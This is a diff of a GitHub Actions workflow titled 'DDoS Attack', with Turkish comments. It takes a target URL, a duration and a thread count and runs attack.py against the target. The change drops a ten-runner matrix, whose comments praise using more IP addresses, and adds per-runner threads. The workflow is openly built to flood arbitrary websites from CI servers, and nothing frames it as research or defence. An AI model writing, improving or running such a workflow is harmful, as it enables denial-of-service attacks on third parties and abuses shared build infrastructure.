@@ -1,7 +1,6 @@
 name: DDoS Attack
 
 on:
-  # Manuel tetikleme (Workflow -> Run workflow)
   workflow_dispatch:
     inputs:
       target_url:
@@ -12,20 +11,14 @@ on:
         description: 'Saldırı süresi (saniye)'
         required: true
         default: '60'
-      num_jobs:
-        description: 'Kaç adet runner (sunucu) kullanılacak?'
+      threads:
+        description: 'Her sunucuda kaç thread kullanılsın?'
         required: true
-        default: '10' # Bu sayıyı artırarak daha fazla IP adresi kullanabilirsiniz
+        default: '10' # Her sunucu 10 thread açar
 
 jobs:
   ddos:
     runs-on: ubuntu-latest
-    strategy:
-      matrix:
-        # Buradaki 'num_jobs' değeri, kaç adet bağımsız runner (sunucu) oluşturulacağını belirler.
-        # Her runner, kendi IP adresine sahiptir.
-        job_id: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10] 
-      max-parallel: 10 # Aynı anda en fazla 10 runner çalışsın
     steps:
       - name: Checkout code
         uses: actions/checkout@v3
@@ -43,8 +36,9 @@ jobs:
         env:
           TARGET_URL: ${{ github.event.inputs.target_url }}
           DURATION: ${{ github.event.inputs.duration }}
+          THREADS: ${{ github.event.inputs.threads }}
         run: |
-          echo "Runner ID: ${{ matrix.job_id }}"
           echo "Hedef: $TARGET_URL"
           echo "Süre: $DURATION saniye"
-          python attack.py $DURATION
+          echo "Thread Sayısı: $THREADS"
+          python attack.py $DURATION $THREADS
